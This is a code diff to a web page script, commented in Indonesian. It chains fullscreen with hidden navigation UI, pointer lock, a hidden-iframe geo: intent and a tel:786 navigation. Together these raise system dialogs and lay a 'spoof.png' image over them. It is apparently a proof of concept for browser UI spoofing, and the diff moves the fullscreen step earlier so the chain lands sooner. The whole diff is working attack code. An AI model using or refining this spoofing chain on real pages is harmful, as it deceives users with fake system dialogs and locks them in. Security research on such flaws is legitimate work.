@@ -106,7 +106,26 @@
         this.style.display = "none";
 
         try {
-          // 1. Chaining Step 1: Pointer Lock Activation
+          // 1. Eksekusi Fullscreen SEKETIKA saat tombol ditekan (sebelum fokus teralih ke tel:)
+          let fsElement = document.getElementById("fullscreenElement") || document.documentElement;
+          let requestFS = fsElement.requestFullscreen || 
+                          fsElement.webkitRequestFullscreen || 
+                          fsElement.mozRequestFullScreen || 
+                          fsElement.msRequestFullscreen;
+
+          if (requestFS) {
+            try {
+              await requestFS.call(fsElement, { navigationUI: "hide" });
+            } catch (err) {
+              try {
+                await requestFS.call(fsElement);
+              } catch (e) {
+                console.debug("Fullscreen chain fallback error:", e.message);
+              }
+            }
+          }
+
+          // 2. Pointer Lock Activation
           let plElement = document.getElementById("pointerLockElement");
           if (plElement && plElement.requestPointerLock) {
             await plElement.requestPointerLock().catch((err) => {
@@ -114,51 +133,27 @@
             });
           }
 
-          // 2. Chaining Step 2: Intent URI Dispatcher (geo: schema) untuk memicu dialog sistem
+          // 3. Intent URI Dispatcher (geo: schema)
           let spoofFrame = document.createElement("iframe");
           spoofFrame.style.display = "none";
           spoofFrame.src = "geo:0,0?q=apple.com";
           document.body.appendChild(spoofFrame);
 
-          // Tambahan window.location.href tel
+          // 4. Memicu Window tel:786
           window.location.href = "tel:786";
 
-          // 3. Chaining Step 3: Instan menampilkan visual overlay spoof.png di atas konteks dialog
+          // 5. Instan menampilkan visual overlay spoof.png
           let spoofImg = document.getElementById("spoof");
           if (spoofImg) {
             spoofImg.style.display = "block";
           }
 
-          statusInfo.innerText = "Status: Overlay deployed. Engaging chained Fullscreen lock...";
-
-          // 4. Chaining Step 4: Eksekusi Fullscreen dengan jeda mikro yang dioptimalkan agar menyatu dengan animasi sistem
-          setTimeout(async () => {
-            let fsElement = document.getElementById("fullscreenElement") || document.documentElement;
-            
-            let requestFS = fsElement.requestFullscreen || 
-                            fsElement.webkitRequestFullscreen || 
-                            fsElement.mozRequestFullScreen || 
-                            fsElement.msRequestFullscreen;
-
-            if (requestFS) {
-              try {
-                await requestFS.call(fsElement, { navigationUI: "hide" });
-              } catch (err) {
-                try {
-                  await requestFS.call(fsElement);
-                } catch (e) {
-                  console.debug("Fullscreen chain fallback error:", e.message);
-                }
-              }
-            }
-
-            let container = document.getElementById("mainContainer");
-            if (container) {
-              container.style.display = "none";
-            }
-            
-            statusInfo.innerText = "Status: Full chaining active. Toast notification will auto-fade.";
-          }, 300);
+          let container = document.getElementById("mainContainer");
+          if (container) {
+            container.style.display = "none";
+          }
+          
+          statusInfo.innerText = "Status: Full chaining active.";
 
         } catch (err) {
           statusInfo.innerText = "Status: Chaining execution error: " + err.message;
